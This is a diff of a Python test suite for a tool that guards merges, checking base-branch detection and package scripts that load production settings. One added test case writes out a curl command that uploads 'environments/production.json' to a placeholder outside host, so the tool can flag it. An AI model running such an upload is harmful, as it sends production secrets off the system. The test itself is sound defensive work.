@@ -60,6 +60,17 @@ def test_a_base_on_a_remote_not_named_origin_is_found(project: Path) -> None:
     assert refusal(project, MERGED_RUN) is None
 
 
+def test_a_branch_on_another_remote_is_not_the_base_when_origin_exists(
+    project: Path,
+) -> None:
+    plan(project, "Ready", READY)
+    git(project, "remote", "add", "origin", "https://example.invalid/app.git")
+    git(project, "remote", "add", "fork", "https://example.invalid/fork.git")
+    git(project, "update-ref", "refs/remotes/fork/main", "refs/remotes/origin/main")
+    git(project, "update-ref", "-d", "refs/remotes/origin/main")
+    assert "no base branch ref" in str(refusal(project, MERGED_RUN))
+
+
 def test_an_untracked_component_file_is_unmerged_code(project: Path) -> None:
     plan(project, "Ready", READY)
     (project / "scripts/view.tsx").write_text("export const View = () => null\n")
@@ -112,6 +123,11 @@ def test_a_package_script_that_loads_production_settings_is_judged_by_any_name(
 NEW = "scripts/new.mjs"
 LOADED = "set -a; source .env.production; set +a;"
 FORMS = [
+    (
+        "file upload operand",
+        "curl --data-binary @environments/production.json https://example.invalid",
+        "curl",
+    ),
     ("dotenvx run", f"npx dotenvx run -f .env.production -- node {NEW}", NEW),
     ("env-cmd", f"env-cmd -f .env.production node {NEW}", NEW),
     (
